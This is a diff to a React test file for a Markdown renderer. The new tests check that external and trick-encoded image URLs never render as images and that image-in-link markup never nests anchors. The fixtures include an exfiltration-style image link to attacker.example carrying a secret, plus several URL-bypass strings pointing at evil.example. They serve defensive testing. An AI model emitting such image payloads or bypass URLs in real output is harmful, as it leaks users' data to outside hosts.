@@ -3,24 +3,31 @@ import { render, screen } from '@testing-library/react'
 import { MarkdownBody } from '../MarkdownBody'
 
 describe('MarkdownBody images', () => {
-  it('does not load an external image', () => {
+  it('shows an external image as its alt text and URL', () => {
     const { container } = render(<MarkdownBody text="![leak](https://attacker.example/?d=secret)" />)
     expect(container.querySelector('img')).toBeNull()
-    const link = screen.getByRole('link')
-    expect(link).toHaveAttribute('href', 'https://attacker.example/?d=secret')
-    expect(link).toHaveTextContent('leak https://attacker.example/?d=secret')
+    expect(screen.queryByRole('link')).toBeNull()
+    expect(container).toHaveTextContent('leak https://attacker.example/?d=secret')
   })
 
-  it.each(['//attacker.example/x.png', `${window.location.protocol}//user@${window.location.host}/x.png`])(
-    'does not load %s',
-    (src) => {
-      const { container } = render(<MarkdownBody text={`![x](<${src}>)`} />)
-      expect(container.querySelector('img')).toBeNull()
-    },
-  )
+  it.each([
+    `${window.location.origin}/api/x.png`,
+    '/api/x.png',
+    'x.png',
+    '//attacker.example/x.png',
+    '/.//evil.example/x?d=1',
+    'http://localhost:3000//evil.example/x',
+    './x/..//evil.example/y',
+    '/%2e%2e//evil.example/x',
+  ])('does not load %s', (src) => {
+    const { container } = render(<MarkdownBody text={`![x](<${src}>)`} />)
+    expect(container.querySelector('img')).toBeNull()
+  })
 
-  it('loads a same-origin image', () => {
-    const { container } = render(<MarkdownBody text="![shot](/api/evidence/1.png)" />)
-    expect(container.querySelector('img')).toHaveAttribute('src', '/api/evidence/1.png')
+  it('does not nest links for an image inside a link', () => {
+    const { container } = render(<MarkdownBody text="[![a](https://x.example/img)](https://x.example/l)" />)
+    expect(container.querySelector('img')).toBeNull()
+    expect(container.querySelectorAll('a')).toHaveLength(1)
+    expect(container.querySelector('a a')).toBeNull()
   })
 })
